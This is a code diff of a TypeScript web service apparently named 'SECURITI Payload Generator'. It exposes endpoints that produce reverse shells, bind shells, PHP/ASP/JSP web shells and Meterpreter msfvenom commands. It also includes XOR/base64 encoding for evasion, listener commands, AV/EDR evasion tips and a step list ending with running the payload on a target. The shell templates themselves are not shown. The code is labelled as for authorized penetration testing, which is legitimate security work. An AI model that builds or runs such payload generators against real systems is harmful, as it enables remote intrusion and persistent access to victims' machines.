+        case 'rev-nc':
+          result = generateNcReverseShell(body);
+          break;
+        case 'bind-nc':
+          result = generateNcBindShell(body);
+          break;
+        case 'webshell-php':
+          result = generatePHPWebShell(body);
+          break;
+        case 'webshell-asp':
+          result = generateASPWebShell(body);
+          break;
+        case 'webshell-jsp':
+          result = generateJSPWebShell(body);
+          break;
+        default:
+          return errorResponse(`Unknown payload type: ${body.type}. Available types: ${PAYLOAD_TYPES.map(t => t.id).join(', ')}`, 400);
       }
       
-      // ==========================================
-      // WEB SHELL GENERATION
-      // ==========================================
-      if (path === '/api/payload/web-shell' && req.method === 'POST') {
-        const body: WebShellRequest = await req.json();
-        const { language, password, obfuscate } = body;
-        
-        if (!language) {
-          return middleware.createResponse(
-            { error: 'Missing required field: language' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        const shells = generateWebShell(language, password, obfuscate);
-        
-        // Log operation
-        operationLog.push({
-          timestamp: new Date().toISOString(),
-          operation: 'web_shell_generation',
-          ip: req.headers.get('X-Forwarded-For') || 'unknown',
-          payloadType: language,
-          success: true
-        });
-        
-        logger.audit('Web shell generated', {
-          action: 'GENERATE_WEB_SHELL',
-          resource: 'webshell',
-          ip: req.headers.get('X-Forwarded-For'),
-          success: true,
-          details: { language, hasPassword: !!password, obfuscated: obfuscate }
-        });
-        
-        return middleware.createResponse({
-          success: true,
-          language,
-          shells,
-          count: shells.length,
-          warning: '⚠️ FOR AUTHORIZED PENETRATION TESTING ONLY',
-          detectionTips: [
-            'Web shells are detected by AV/EDR via signature matching',
-            'Obfuscation may bypass basic detection but not behavioral analysis',
-            'Upload locations to check: /uploads/, /images/, /temp/, /cache/'
-          ]
-        }, req);
-      }
+      // Log operation
+      operationLog.push({
+        timestamp: new Date().toISOString(),
+        operation: 'generate',
+        ip: request.headers.get('x-forwarded-for') || 'unknown',
+        payloadType: body.type,
+        success: true
+      });
       
-      // ==========================================
-      // BIND SHELL GENERATION
-      // ==========================================
-      if (path === '/api/payload/bind-shell' && req.method === 'POST') {
-        const body: BindShellRequest = await req.json();
-        const { type, port, encode, shell } = body;
-        
-        if (!type || !port) {
-          return middleware.createResponse(
-            { error: 'Missing required fields: type, port' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        const payloads = generateBindShell(type, port);
-        
-        // Apply encoding if requested
-        let processedPayloads = payloads;
-        if (encode) {
-          processedPayloads = payloads.map(p => ({
-            original: p,
-            encoded: applyEncoding(p, encode),
-            encoding: encode
-          }));
-        }
-        
-        logger.audit('Bind shell generated', {
-          action: 'GENERATE_BIND_SHELL',
-          resource: 'payload',
-          ip: req.headers.get('X-Forwarded-For'),
-          success: true,
-          details: { type, port }
-        });
-        
-        return middleware.createResponse({
-          success: true,
-          type,
-          listenPort: port,
-          payloads: processedPayloads,
-          connectCommand: `nc ${ip || 'TARGET_IP'} ${port}`,
-          warning: '⚠️ Bind shells listen on target - use with caution!'
-        }, req);
-      }
+      logger.info(`Generated payload: ${result.type}, encoding: ${result.encoding}`);
+      return jsonResponse(result);
       
-      // ==========================================
-      // METERPRETER PAYLOAD GENERATION
-      // ==========================================
-      if (path === '/api/payload/meterpreter' && req.method === 'POST') {
-        const body = await req.json();
-        const { platform, lhost, lport } = body;
-        
-        if (!platform || !lhost || !lport) {
-          return middleware.createResponse(
-            { error: 'Missing required fields: platform, lhost, lport' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        const payloads = generateMeterpreterPayload(platform, lhost, lport);
-        
-        logger.audit('Meterpreter payload generated', {
-          action: 'GENERATE_METERPRETER',
-          resource: 'payload',
-          ip: req.headers.get('X-Forwarded-For'),
-          success: true,
-          details: { platform, lhost, lport }
-        });
-        
-        return middleware.createResponse({
-          success: true,
-          platform,
-          lhost,
-          lport,
-          commands: payloads,
-          note: 'These are msfvenom commands - requires Metasploit Framework installed',
-          setupGuide: {
-            step1: 'Start MSF handler: msfconsole',
-            step2: `Use exploit/multi/handler, set PAYLOAD appropriate to ${platform}`,
-            step3: `Set LHOST=${lhost}, LPORT=${lport}`,
-            step4: 'Run exploit, then execute generated payload on target'
-          }
-        }, req);
-      }
-      
-      // ==========================================
-      // ENCODING ENDPOINT
-      // ==========================================
-      if (path === '/api/encode' && req.method === 'POST') {
-        const body = await req.json();
-        const { payload, encoding, xorKey } = body;
-        
-        if (!payload || !encoding) {
-          return middleware.createResponse(
-            { error: 'Missing required fields: payload, encoding' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        let result: any = { original: payload, encoding };
-        
-        try {
-          switch (encoding.toLowerCase()) {
-            case 'base64':
-              result.encoded = base64Encode(payload);
-              result.decodeCommand = `echo '${result.encoded}' | base64 -d`;
-              break;
-            case 'hex':
-              result.encoded = hexEncode(payload);
-              result.decodeCommand = `echo '${result.encoded}' | xxd -r -p`;
-              break;
-            case 'url':
-            case 'urlencode':
-              result.encoded = urlEncode(payload);
-              result.decodeCommand = `python3 -c "import urllib.parse; print(urllib.parse.unquote('${result.encoded}'))"`;
-              break;
-            case 'double-url':
-              result.encoded = doubleUrlEncode(payload);
-              break;
-            case 'xor':
-              if (!xorKey) throw new Error('XOR encoding requires xorKey');
-              const xorResult = xorEncode(payload, xorKey);
-              result.encoded = xorResult.encoded;
-              result.decoder = xorResult.decoder;
-              break;
-            default:
-              throw new Error(`Unsupported encoding: ${encoding}`);
-          }
-          
-          result.success = true;
-        } catch (error: any) {
-          result.success = false;
-          result.error = error.message;
-        }
-        
-        logger.info('Encoding applied', { encoding, payloadLength: payload.length });
-        
-        return middleware.createResponse(result, req);
-      }
-      
-      // ==========================================
-      // LISTENER COMMAND GENERATION
-      // ==========================================
-      if (path === '/api/listener/generate' && req.method === 'POST') {
-        const body: ListenerRequest = await req.json();
-        const { type, ip, port, ssl } = body;
-        
-        if (!type || !port) {
-          return middleware.createResponse(
-            { error: 'Missing required fields: type, port' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        const command = generateListenerCommand(type, ip || '0.0.0.0', port, ssl);
-        
-        return middleware.createResponse({
-          success: true,
-          listenerType: type,
-          command,
-          alternatives: Object.keys({
-            nc: true, ncat: true, socat: true, metasploit: true
-          }).filter(k => k !== type)
-        }, req);
-      }
-      
-      // ==========================================
-      // GET AVAILABLE PAYLOAD TYPES
-      // ==========================================
-      if (path === '/api/types' && req.method === 'GET') {
-        return middleware.createResponse({
-          reverseShells: ['bash', 'python', 'perl', 'php', 'nc', 'powershell', 'ruby', 'nodejs', 'java', 'awk', 'socat'],
-          webShells: ['php', 'asp', 'aspx', 'jsp', 'python'],
-          bindShells: ['nc', 'python', 'php', 'perl', 'ruby', 'socat'],
-          encodings: ['base64', 'hex', 'url', 'double-url', 'xor'],
-          meterpreterPlatforms: ['windows', 'linux', 'python', 'php', 'android', 'osx']
-        }, req);
-      }
-      
-      // ==========================================
-      // AUDIT LOG ENDPOINT
-      // ==========================================
-      if (path === '/api/audit/log' && req.method === 'GET') {
-        return middleware.createResponse({
-          totalOperations: operationLog.length,
-          operations: operationLog.slice(-100), // Last 100 operations
-          warning: 'Audit log for compliance and forensics'
-        }, req);
-      }
-      
-      // 404 Handler
-      return middleware.createResponse({
-        error: 'Not Found',
-        availableEndpoints: [
-          'GET /health',
-          'GET /api/types',
-          'POST /api/payload/reverse-shell',
-          'POST /api/payload/web-shell',
-          'POST /api/payload/bind-shell',
-          'POST /api/payload/meterpreter',
-          'POST /api/encode',
-          'POST /api/listener/generate',
-          'GET /api/audit/log'
-        ]
-      }, req, { status: 404 });
-      
-    } catch (error: any) {
-      logger.error('Request processing failed', error, { path });
-      return middleware.createResponse(
-        { error: error.message || 'Internal server error' },
-        req,
-        { status: 500 }
-      );
+    } catch (e) {
+      logger.error('Payload generation failed', e);
+      return errorResponse('Failed to generate payload', 500);
     }
   }
+  
+  // Analyze payload
+  if (path === '/api/analyze' && request.method === 'POST') {
+    const auth = checkAuth(request);
+    if (!auth.authorized) {
+      return errorResponse(auth.error!, 401);
+    }
+    
+    try {
+      const body = await request.json() as { payload?: string };
+      
+      if (!body.payload) {
+        return errorResponse('Payload content is required', 400);
+      }
+      
+      const result = analyzePayload(body.payload);
+      logger.info(`Analyzed payload: classified as ${result.classifiedAs}, risk: ${result.riskScore}`);
+      return jsonResponse(result);
+      
+    } catch (e) {
+      logger.error('Analysis failed', e);
+      return errorResponse('Failed to analyze payload', 500);
+    }
+  }
+  
+  // Decode payload
+  if (path === '/api/decode' && request.method === 'POST') {
+    const auth = checkAuth(request);
+    if (!auth.authorized) {
+      return errorResponse(auth.error!, 401);
+    }
+    
+    try {
+      const body = await request.json() as { data?: string; encoding?: string; xorKey?: string };
+      
+      if (!body.data) {
+        return errorResponse('Data to decode is required', 400);
+      }
+      
+      if (!body.encoding) {
+        // Auto-detect encoding
+        const analysis = analyzePayload(body.data);
+        if (analysis.detectedEncodings.length > 0) {
+          const bestMatch = analysis.detectedEncodings[0];
+          const scheme = ENCODING_SCHEMES.find(e => e.name === bestMatch.scheme);
+          if (scheme) {
+            let decoded: string;
+            if (scheme.id === 'xor') {
+              decoded = scheme.decode(body.data, body.xorKey || '\x42');
+            } else {
+              decoded = scheme.decode(body.data);
+            }
+            
+            return jsonResponse({
+              autoDetected: true,
+              encodingUsed: scheme.name,
+              confidence: bestMatch.confidence,
+              decoded,
+              remainingLayers: analysis.detectedEncodings.length - 1
+            });
+          }
+        }
+        return errorResponse('Could not auto-detect encoding. Specify encoding parameter.', 400);
+      }
+      
+      // Use specified encoding
+      const scheme = ENCODING_SCHEMES.find(e => e.id === body.encoding);
+      if (!scheme) {
+        return errorResponse(`Unknown encoding: ${body.encoding}. Available: ${ENCODING_SCHEMES.map(e => e.id).join(', ')}`, 400);
+      }
+      
+      let decoded: string;
+      if (scheme.id === 'xor') {
+        decoded = scheme.decode(body.data, body.xorKey || '\x42');
+      } else {
+        decoded = scheme.decode(body.data);
+      }
+      
+      return jsonResponse({
+        autoDetected: false,
+        encodingUsed: scheme.name,
+        decoded,
+        originalSize: body.data.length,
+        decodedSize: decoded.length
+      });
+      
+    } catch (e) {
+      logger.error('Decoding failed', e);
+      return errorResponse('Failed to decode data. Check encoding and data format.', 400);
+    }
+  }
+  
+  return errorResponse('Not found', 404);
+}
+
+// ============================================================================
+// UTILITY FUNCTIONS
+// ============================================================================
+
+function jsonResponse(data: unknown, status = 200): Response {
+  return new Response(JSON.stringify(data, null, 2), {
+    status,
+    headers: {
+      'Content-Type': 'application/json',
+      'Access-Control-Allow-Origin': '*',
+      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+      'Access-Control-Allow-Headers': 'Content-Type, Authorization, X-API-Key'
+    }
+  });
+}
+
+function errorResponse(message: string, status = 400): Response {
+  return jsonResponse({ error: message, status }, status);
+}
+
+// ============================================================================
+// SERVER STARTUP
+// ============================================================================
+
+console.log(`💀 Starting SECURITI Payload Generator Service on port ${PORT}`);
+console.log(`   Payload Types: ${PAYLOAD_TYPES.length}`);
+console.log(`   Encoding Schemes: ${ENCODING_SCHEMES.length}`);
+
+serve({
+  port: PORT,
+  fetch: (request) => middleware.runPipeline(request).continue 
+    ? handleRequest(request)
+    : middleware.runPipeline(request).response!
 });
 
-// ============================================================================
-// STARTUP
-// ============================================================================
-
-console.log(`
-╔═══════════════════════════════════════════════════════════════╗
-║                                                               ║
-║   🎯 SECURITI PAYLOAD GENERATOR (REAL)                       ║
-║   ─────────────────────────────                               ║
-║   Actual Attack Payload Generation                            ║
-║                                                               ║
-║   ⚠️  WARNING: Generates REAL working attack payloads!   ⚠️  ║
-║   For AUTHORIZED security testing only!                       ║
-║                                                               ║
-║   Features:                                                   ║
-║   • Real Reverse Shells (11 types)                            ║
-║   • Real Web Shells (5 languages)                             ║
-║   • Bind Shells (6 variants)                                  ║
-║   • Meterpreter Templates                                     ║
-║   • Real Encoding (Base64, Hex, XOR, etc.)                    ║
-║   • Authentication Required                                   ║
-║   • Full Audit Logging                                        ║
-║                                                               ║
-║   Port: ${PORT}                                                  ║
-║   Status: Running ✅                                          ║
-║                                                               ║
-╚═══════════════════════════════════════════════════════════════╝
-`);
-
-logger.info('Payload Generator service started', { port: PORT, mode: 'REAL' });
-
-export { server };
+logger.info(`Payload Generator service started on port ${PORT}`);
